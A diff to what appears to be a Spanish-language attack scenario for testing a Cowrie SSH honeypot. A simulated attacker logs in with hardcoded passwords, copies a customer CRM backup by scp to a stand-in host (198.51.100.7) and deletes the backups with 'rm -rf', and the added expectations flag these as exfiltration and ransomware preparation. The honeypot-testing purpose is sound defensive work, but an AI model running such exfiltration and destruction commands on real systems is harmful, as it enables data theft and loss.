@@ -147,6 +147,18 @@ ataques:
         entrar 'cat /home/jgarcia/.bash_history' | grep -q 'acme-db03.acme.es' || { echo 'el historial no salta al mundo'; exit 1; }
         # El acceso del mundo (el que la web deja ver en su script de despliegue) abre el SSH.
         sshpass -p 'Pino4321@' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -p ${puertoSsh} jgarcia@127.0.0.1 id | grep -q 'uid=1000(jgarcia)' || { echo 'el acceso del mundo no abre el SSH'; exit 1; }
+  # La joya al final: como root, mira las copias, se lleva el CRM y borra las copias.
+  - imagen: atacante
+    puedeFallar: false
+    orden:
+      - sh
+      - -c
+      - |
+        entrar() { sshpass -p 'Prueba-2026' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -p ${puertoSsh} root@127.0.0.1 "$1"; }
+        entrar 'ls -la /srv/backups' | grep -q crm_clientes || { echo 'no está la joya'; exit 1; }
+        entrar 'scp /srv/backups/crm_clientes_2026-11.sql loot@198.51.100.7:/drop/' || true
+        entrar 'rm -rf /srv/backups' || true
+        exit 0
 espera:
   - { accion: conexion, conexion: true }
   - { accion: autenticacion, detalle: { password: root, eventid: cowrie.login.failed } }
@@ -200,4 +212,15 @@ espera:
       accion: autenticacion,
       usuario: jgarcia,
       detalle: { eventid: cowrie.login.success, password: Pino4321@ }
+    }
+  # La joya: lo que se lleva (con el destino) y la preparación del ransomware.
+  - {
+      accion: comando,
+      severidad: critica,
+      detalle: { eventid: cowrie.sugardaddy.joya, resultado: exfiltration, destino: 198.51.100.7 }
+    }
+  - {
+      accion: comando,
+      severidad: critica,
+      detalle: { eventid: cowrie.sugardaddy.joya, resultado: ransomware }
     }
